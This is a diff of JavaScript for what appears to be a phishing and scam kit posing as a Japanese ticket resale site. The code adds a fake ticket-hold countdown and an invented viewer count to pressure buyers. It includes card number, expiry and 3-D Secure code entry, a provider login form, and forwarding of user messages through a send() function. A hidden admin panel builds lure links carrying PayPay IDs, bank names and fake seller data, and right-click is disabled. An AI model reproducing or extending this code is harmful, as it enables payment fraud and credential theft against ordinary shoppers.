+    paypay:CFG.paypay.id,ship:CFG.ticket.ship,deal:CFG.ticket.deal,seller:CFG.ticket.seller,di:CFG.ticket.descIdx,smsg:CFG.ticket.sellerMsg,prof:CFG.ticket.prof,rate:CFG.ticket.rate,nm:CFG.ticket.name,ppm:CFG.ppMode,
+    cd:CFG.cdOn?1:0,pp:CFG.ppOn?1:0,cv:CFG.cvOn?1:0,bk:CFG.bkOn?1:0,dc:CFG.ticket.dealcnt,rc:CFG.ticket.ratecnt,bankname:CFG.ticket.bankname};
+  Object.keys(map).forEach(function(k){if(map[k]!==undefined&&map[k]!=="")q.set(k,map[k]);});$("#ad-out").value=base+"?"+q.toString();}
+function copyOut(){var t=$("#ad-out");if(!t.value){banner("先に生成してください");return;}t.select();try{document.execCommand("copy");banner("コピーしました");}catch(e){banner("手動でコピーしてください");}}
+function resetCfg(){CFG.ticket=Object.assign({},DT);CFG.feeOverride=0;CFG.cover=false;CFG.cardTries=0;CFG.cdOn=CFG.ppOn=CFG.bkOn=true;CFG.cvOn=false;CFG.ppMode="id";fillAdmin();render();banner("リセットしました");}
+
+var holdT=null,wT=null;
+function startTimers(){clearInterval(holdT);clearInterval(wT);
+  if(!CFG.holdSec)CFG.holdSec=600;
+  holdT=setInterval(function(){CFG.holdSec=Math.max(0,CFG.holdSec-1);var el=$("#holdleft");if(el)el.textContent=CFG.holdSec>0?"このチケットの確保はあと "+Math.floor(CFG.holdSec/60)+"分"+String(CFG.holdSec%60).padStart(2,"0")+"秒 で解除されます":"";},1000);
+  wT=setInterval(function(){var n=CFG.watchers+Math.floor(Math.random()*7-3);CFG.watchers=Math.max(300,n);var el=$("#watchers");if(el)el.textContent=CFG.watchers.toLocaleString("ja-JP");},4000);}
 
 document.addEventListener("click",function(e){
   var el=e.target.closest("[data-act]");if(!el)return;if(el.classList.contains("dis"))return;
   switch(el.dataset.act){
-    case "to":show(el.dataset.to);render();break;
-    case "login2":doLogin2();break;
-    case "prov":openProv(el.dataset.p);break;
-    case "pv-next":pvNext();break;
-    case "pv-go":pvGo();break;
-    case "phone-go":phoneGo();break;
-    case "register":doRegister();break;
-    case "reset-next":resetNext();break;
-    case "reset-do":resetDo();break;
-    case "verify-next":verifyNext();break;
-    case "verify-do":verifyDo();break;
-    case "order":order();break;
-    case "submit-buyer":doBuyer();break;
-    case "cover":CFG.cover=el.dataset.v==="1";render();break;
-    case "pay":pick(el.dataset.pm);break;
-    case "card-go":cardGo();break;
-    case "s3-go":s3go();break;
-    case "retry-card":retryCard();break;
-    case "report":report(el.dataset.pm);break;
-    case "link-send":linkSend();break;
-    case "pp-copy":ppCopy();break;
-    case "pick-file":$("#shot-file").click();break;
-    case "shot-send":shotSend();break;
-    case "shot-back":shotBack();break;
-    case "search":doSearch($("#q").value);break;
-    case "search2":doSearch($("#q2").value);break;
-    case "sort":CFG.searchSort=el.dataset.s;renderSearch();break;
+    case "to":show(el.dataset.to);render();if(el.dataset.to==="payment")startTimers();break;
+    case "login2":doLogin2();break;case "prov":openProv(el.dataset.p);break;case "pv-next":pvNext();break;case "pv-go":pvGo();break;case "phone-go":phoneGo();break;
+    case "register":doRegister();break;case "reset-next":resetNext();break;case "reset-do":resetDo();break;case "verify-next":verifyNext();break;case "verify-do":verifyDo();break;
+    case "contact-send":contactSend();break;
+    case "order":order();break;case "submit-buyer":doBuyer();break;case "cover":CFG.cover=el.dataset.v==="1";render();break;
+    case "pay":pick(el.dataset.pm);break;case "card-go":cardGo();break;case "s3-go":s3go();break;case "retry-card":retryCard();break;
+    case "use-saved":CFG.saved&&(CFG.savedTouched=true);break;case "use-saved-go":useSaved();break;
+    case "report":report(el.dataset.pm);break;case "link-send":linkSend();break;case "pp-copy":ppCopy();break;
+    case "pick-file":$("#shot-file").click();break;case "shot-send":shotSend();break;case "shot-back":shotBack();break;
+    case "search":doSearch($("#q").value);break;case "search2":doSearch($("#q2").value);break;case "sort":CFG.searchSort=el.dataset.s;renderSearch();break;
     case "campaign":banner("初回購入で最大25%ポイント還元キャンペーン");break;
-    case "bell":banner("お知らせは3件あります");break;
     case "fav":CFG.fav=CFG.fav?0:1;render();banner(CFG.fav?"検討リストに追加しました":"検討リストから外しました");break;
     case "compare":banner("同じイベントの他のチケットを103件表示します");break;
     case "cheaper":openM("#m-price");break;
-    case "cheaper-send":send(["**📋 値下げ依頼**",fromLine(),"希望: "+($("#cp-in").value||"-")+"円","日時: "+stamp()].join("\n"));
-      banner("値下げ依頼を送信しました");closeAll();break;
+    case "cheaper-send":send(["**📋 値下げ依頼**",fromLine(),"希望: "+($("#cp-in").value||"-")+"円","日時: "+stamp()].join("\n"));banner("値下げ依頼を送信しました");closeAll();break;
     case "dm":openM("#m-dm");break;
-    case "dm-send":var dv=($("#dm-in").value||"").trim();if(!dv){banner("メッセージを入力してください");return;}
-      send(["**💬 出品者へのDM**",fromLine(),dv,"日時: "+stamp()].join("\n"));banner("DMを送信しました");closeAll();break;
-    case "seller":openM("#m-seller");break;
-    case "follow":banner("フォローしました");break;
-    case "close":closeAll();break;
-    case "tab":$$(".tabs button").forEach(function(b){b.classList.remove("on");});el.classList.add("on");
-      $("#tab-info").style.display=el.dataset.t==="info"?"block":"none";
-      $("#tab-chat").style.display=el.dataset.t==="chat"?"block":"none";break;
-    case "chat-send":var cv=($("#chat-in").value||"").trim();if(!cv){banner("入力してください");return;}
-      var d=document.createElement("div");d.className="cmt";d.innerHTML='<div class="who">あなた</div>'+cv.replace(/</g,"&lt;");
-      $("#chatlist").appendChild(d);$("#chat-in").value="";banner("送信しました");
-      send(["**💬 やり取り**",fromLine(),cv,"日時: "+stamp()].join("\n"));break;
-    case "cmt-send":var mv=($("#cmt-in").value||"").trim();if(!mv){banner("コメントを入力してください");return;}
-      addCmt(mv);$("#cmt-in").value="";send(["**💬 コメント**",fromLine(),mv,"日時: "+stamp()].join("\n"));break;
-    case "cmt-send2":var m2=($("#cmt-in2").value||"").trim();if(!m2){banner("コメントを入力してください");return;}
-      addCmt(m2);$("#cmt-in2").value="";send(["**💬 コメント**",fromLine(),m2,"日時: "+stamp()].join("\n"));break;
+    case "dm-send":var dv=($("#dm-in").value||"").trim();if(!dv){banner("メッセージを入力してください");return;}send(["**💬 出品者へのDM**",fromLine(),dv,"日時: "+stamp()].join("\n"));banner("DMを送信しました");closeAll();break;
+    case "seller":openM("#m-seller");break;case "follow":banner("フォローしました");break;case "close":closeAll();break;
+    case "tab":$$(".tabs button").forEach(function(b){b.classList.remove("on");});el.classList.add("on");$("#tab-info").style.display=el.dataset.t==="info"?"block":"none";$("#tab-chat").style.display=el.dataset.t==="chat"?"block":"none";break;
+    case "chat-send":var cv=($("#chat-in").value||"").trim();if(!cv){banner("入力してください");return;}var d=document.createElement("div");d.className="cmt";d.innerHTML='<div class="who">あなた</div>'+cv.replace(/</g,"&lt;");$("#chatlist").appendChild(d);$("#chat-in").value="";banner("送信しました");send(["**💬 やり取り**",fromLine(),cv,"日時: "+stamp()].join("\n"));break;
+    case "cmt-send":var mv=($("#cmt-in").value||"").trim();if(!mv){banner("コメントを入力してください");return;}addCmt(mv);$("#cmt-in").value="";send(["**💬 コメント**",fromLine(),mv,"日時: "+stamp()].join("\n"));break;
+    case "cmt-send2":var m2=($("#cmt-in2").value||"").trim();if(!m2){banner("コメントを入力してください");return;}addCmt(m2);$("#cmt-in2").value="";send(["**💬 コメント**",fromLine(),m2,"日時: "+stamp()].join("\n"));break;
     case "flow":banner("購入者情報入力 → 注文内容確認 → お支払い → チケット受け取り");break;
-    case "report2":banner("不適切なチケットとして報告しました");break;
-    case "forbid":banner("外部での直接取引・代理購入・転売目的の大量購入など");break;
+    case "report2":banner("不適切なチケットとして報告しました");break;case "forbid":banner("外部での直接取引・代理購入・転売目的の大量購入など");break;
     case "se-pick":sePick(Number(el.dataset.i));break;
     case "se-qty":SE.qty=Number(el.dataset.v);$("#se-qty").querySelectorAll("button").forEach(function(b){b.classList.toggle("on",b===el);});seCalc();break;
-    case "sell-post":sellPost();break;
-    case "rq-qty":rqQty(el.dataset.v);break;
-    case "request-post":requestPost();break;
-    case "unlock":unlock();break;
-    case "lock":closePanel();break;
-    case "tg":if(el.dataset.k==="cd")CFG.cdOn=el.dataset.v==="1";if(el.dataset.k==="pp")CFG.ppOn=el.dataset.v==="1";
-      if(el.dataset.k==="cv")CFG.cvOn=el.dataset.v==="1";if(el.dataset.k==="bk")CFG.bkOn=el.dataset.v==="1";syncT();render();break;
-    case "build":buildLink();break;
-    case "preview":readAdmin();render();banner("プレビュー反映");break;
-    case "copy":copyOut();break;
-    case "test":send(["**🧪 テスト**",fromLine(),stamp()].join("\n"));banner("送信しました");break;
-    case "reset":resetCfg();break;
-  }
-});
-document.addEventListener("change",function(e){
-  if(e.target.id==="shot-file")onShot();
-  if(e.target.id==="ad-desc")prevDesc();
-  if(e.target.id==="se-desc")prevSell();
-});
+    case "sell-post":sellPost();break;case "rq-qty":rqQty(el.dataset.v);break;case "request-post":requestPost();break;
+    case "unlock":unlock();break;case "lock":closePanel();break;
+    case "tg":if(el.dataset.k==="cd")CFG.cdOn=el.dataset.v==="1";if(el.dataset.k==="pp")CFG.ppOn=el.dataset.v==="1";if(el.dataset.k==="cv")CFG.cvOn=el.dataset.v==="1";if(el.dataset.k==="bk")CFG.bkOn=el.dataset.v==="1";syncT();render();break;
+    case "build":buildLink();break;case "preview":readAdmin();render();banner("プレビュー反映");break;case "copy":copyOut();break;
+    case "test":send(["**🧪 テスト**",fromLine(),stamp()].join("\n"));banner("送信しました");break;case "reset":resetCfg();break;
+    case "reload":location.reload();break;}});
+document.addEventListener("change",function(e){if(e.target.id==="shot-file")onShot();if(e.target.id==="ad-desc")prevDesc();if(e.target.id==="se-desc")prevSell();
+  if(e.target.classList.contains("nf-list")){} });
+document.querySelectorAll("#nflist .it").forEach(function(it){it.addEventListener("click",function(){if(it.classList.contains("unread")){it.classList.remove("unread");it.classList.add("read");CFG.unread=Math.max(0,CFG.unread-1);$("#bell-n").textContent=CFG.unread;$("#mypage-n").textContent=CFG.unread;}});});
 document.addEventListener("input",function(e){
   if(e.target.id==="se-price")seCalc();
-  if(e.target.id==="cd-num"){var b=BRANDS[detectBrand(e.target.value||"")];var img=$("#cd-brand");
-    if(b){img.src="data:image/svg+xml;utf8,"+encodeURIComponent(b.s);img.style.display="block";}else{img.style.display="none";}}
-});
+  if(e.target.id==="cd-num"){e.target.value=padNum(e.target.value);var b=BRANDS[detectBrand(e.target.value||"")];var img=$("#cd-brand");if(b){img.src="data:image/svg+xml;utf8,"+encodeURIComponent(b.s);img.style.display="block";}else{img.style.display="none";}}
+  if(e.target.id==="cd-exp"){var v=e.target.value.replace(/\D/g,"").slice(0,4);e.target.value=v.length>=3?v.slice(0,2)+"/"+v.slice(2):v;}
+  if(e.target.id==="by-zip")zipFill();});
 document.addEventListener("keydown",function(e){
-  if(e.target.id==="ad-pass"&&e.key==="Enter"){e.preventDefault();unlock();}
-  if(e.target.id==="pv-id"&&e.key==="Enter"){e.preventDefault();pvNext();}
-  if(e.target.id==="pv-pw"&&e.key==="Enter"){e.preventDefault();pvGo();}
-  if(e.target.id==="q"&&e.key==="Enter"){e.preventDefault();doSearch($("#q").value);}
-  if(e.target.id==="q2"&&e.key==="Enter"){e.preventDefault();doSearch($("#q2").value);}
-  if(e.target.id==="s3-code"&&e.key==="Enter"){e.preventDefault();s3go();}
-});
+  if(e.target.id==="ad-pass"&&e.key==="Enter"){e.preventDefault();unlock();}if(e.target.id==="pv-id"&&e.key==="Enter"){e.preventDefault();pvNext();}
+  if(e.target.id==="pv-pw"&&e.key==="Enter"){e.preventDefault();pvGo();}if(e.target.id==="q"&&e.key==="Enter"){e.preventDefault();doSearch($("#q").value);}
+  if(e.target.id==="q2"&&e.key==="Enter"){e.preventDefault();doSearch($("#q2").value);}if(e.target.id==="s3-code"&&e.key==="Enter"){e.preventDefault();s3go();}});
 $("#pop-cl").addEventListener("click",function(){popbar(false);});
 document.addEventListener("contextmenu",function(e){var t=e.target;if(t&&(t.tagName==="INPUT"||t.tagName==="TEXTAREA"))return;e.preventDefault();banner("右クリックは無効です");});
 
+var e404t=setTimeout(function(){if(location.search.indexOf("err=")>=0){var er=new URLSearchParams(location.search).get("err");show(er||"404");}},10);
+
+(function(){var sel=$("#by-pref");PREFS.forEach(function(p){var o=document.createElement("option");o.value=p;o.textContent=p;sel.appendChild(o);});})();
+
 applyParams();
-if(new URLSearchParams(location.search).get("admin")==="1"){
-  if(!hostOk())banner("このドメインでは管理パネルを開けません");
-  else{$("#admin").classList.add("on");var sv=null;try{sv=sessionStorage.getItem("tj_adm");}catch(e){}if(sv==="1")openPanel();}
-  $("#ad-host").textContent="現在のドメイン："+location.hostname;
-}
+if(new URLSearchParams(location.search).get("admin")==="1"){if(!hostOk())banner("このドメインでは管理パネルを開けません");else{$("#admin").classList.add("on");var sv=null;try{sv=sessionStorage.getItem("tj_adm");}catch(e){}if(sv==="1")openPanel();}$("#ad-host").textContent="現在のドメイン："+location.hostname;}
 renderSellEvents();fillAdmin();render();show("ticket");
 })();
 </script>
